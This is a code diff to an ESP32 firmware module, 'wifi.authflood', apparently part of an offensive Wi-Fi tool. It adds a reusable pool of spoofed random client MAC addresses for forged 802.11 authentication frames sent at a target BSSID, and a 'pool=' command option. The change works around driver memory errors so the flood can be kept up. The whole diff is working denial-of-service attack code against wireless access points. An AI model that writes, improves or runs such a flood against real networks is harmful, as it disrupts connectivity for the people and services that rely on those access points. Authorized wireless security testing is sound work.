@@ -32,6 +32,10 @@ static uint8_t s_channel = 1;
 static uint8_t s_band = 0;
 static uint16_t s_secs = 30;
 static bool s_configured = false;
+/* 伪造客户端 MAC 池（1–64，默认 16）。每帧换全新随机 MAC 时 C5 驱动约 47 帧后
+ * 开始大量返回 ESP_ERR_NO_MEM；复用一小池 SA 可减少驱动逐 SA 状态分配。 */
+#define AUTHFLOOD_SA_POOL_MAX 64
+static uint8_t s_sa_pool_size = 16;
 
 void mod_authflood_get_status(mod_authflood_status_t *out)
 {
@@ -53,6 +57,13 @@ void mod_authflood_configure(const uint8_t bssid[6], uint8_t channel, uint8_t ba
     s_st.band = s_band;
     s_st.secs = secs;
     portEXIT_CRITICAL(&s_lock);
+}
+
+void mod_authflood_set_pool_size(uint8_t n)
+{
+    if (n >= 1 && n <= AUTHFLOOD_SA_POOL_MAX) {
+        s_sa_pool_size = n;
+    }
 }
 
 static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6])
@@ -125,7 +136,16 @@ static void authflood_task(void *arg)
     uint16_t interval = (sc.deauth_interval_ms >= 10) ? sc.deauth_interval_ms : 20;
 
     uint8_t frame[30];
-    uint8_t sa[6];
+    uint8_t sa_pool[AUTHFLOOD_SA_POOL_MAX][6];
+    uint8_t pool_n = s_sa_pool_size;
+    uint8_t pool_idx = 0;
+    if (pool_n < 1 || pool_n > AUTHFLOOD_SA_POOL_MAX) {
+        pool_n = 16;
+    }
+    for (int i = 0; i < pool_n; i++) {
+        esp_fill_random(sa_pool[i], 6);
+        sa_pool[i][0] = (uint8_t)((sa_pool[i][0] & 0xfe) | 0x02); /* 单播、本地管理 */
+    }
     const int64_t interval_us = (int64_t)interval * 1000LL;
     int64_t start_us = esp_timer_get_time();
     int64_t end_us = s_secs ? (start_us + (int64_t)s_secs * 1000000LL) : 0;
@@ -141,9 +161,12 @@ static void authflood_task(void *arg)
     while (!s_cancel && band_ok && (end_us == 0 || esp_timer_get_time() < end_us)) {
         int round_ok = 0;
         for (int i = 0; i < burst; i++) {
-            /* 每帧新的随机客户端 MAC（本地管理位 = 1，单播位 = 0） */
-            esp_fill_random(sa, 6);
-            sa[0] = (uint8_t)((sa[0] & 0xfe) | 0x02);
+            /* 从预生成的随机客户端 MAC 池取 SA（默认池 16 个） */
+            const uint8_t *sa = sa_pool[pool_idx];
+            pool_idx++;
+            if (pool_idx >= pool_n) {
+                pool_idx = 0;
+            }
             build_auth(frame, s_bssid, sa);
             err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
             if (err == ESP_OK) {
@@ -221,7 +244,7 @@ static esp_err_t authflood_run(int argc, char **argv)
     if (argc >= 3) {
         uint8_t bssid[6];
         if (!chimera_mac_parse(argv[0], bssid)) {
-            printf("usage: run wifi.authflood <bssid> <ch> <2.4g|5g> [secs] [--authorized]\n");
+            printf("usage: run wifi.authflood <bssid> <ch> <2.4g|5g> [secs] [pool=1..64] [--authorized]\n");
             return ESP_ERR_INVALID_ARG;
         }
         long ch = strtol(argv[1], NULL, 10);
@@ -240,7 +263,14 @@ static esp_err_t authflood_run(int argc, char **argv)
         }
         uint16_t secs = 30;
         for (int i = 3; i < argc; i++) {
-            if (argv[i][0] >= '0' && argv[i][0] <= '9') {
+            if (strncmp(argv[i], "pool=", 5) == 0) {
+                long n = strtol(argv[i] + 5, NULL, 10);
+                if (n < 1 || n > AUTHFLOOD_SA_POOL_MAX) {
+                    printf("err: pool 1-%d\n", AUTHFLOOD_SA_POOL_MAX);
+                    return ESP_ERR_INVALID_ARG;
+                }
+                mod_authflood_set_pool_size((uint8_t)n);
+            } else if (argv[i][0] >= '0' && argv[i][0] <= '9') {
                 long s = strtol(argv[i], NULL, 10);
                 if (s < 0 || s > 3600) {
                     printf("err: secs 0-3600\n");
@@ -251,7 +281,7 @@ static esp_err_t authflood_run(int argc, char **argv)
         }
         mod_authflood_configure(bssid, (uint8_t)ch, band, secs);
     } else if (!s_configured) {
-        printf("usage: run wifi.authflood <bssid> <ch> <2.4g|5g> [secs] [--authorized]\n");
+        printf("usage: run wifi.authflood <bssid> <ch> <2.4g|5g> [secs] [pool=1..64] [--authorized]\n");
         return ESP_ERR_INVALID_ARG;
     }
 
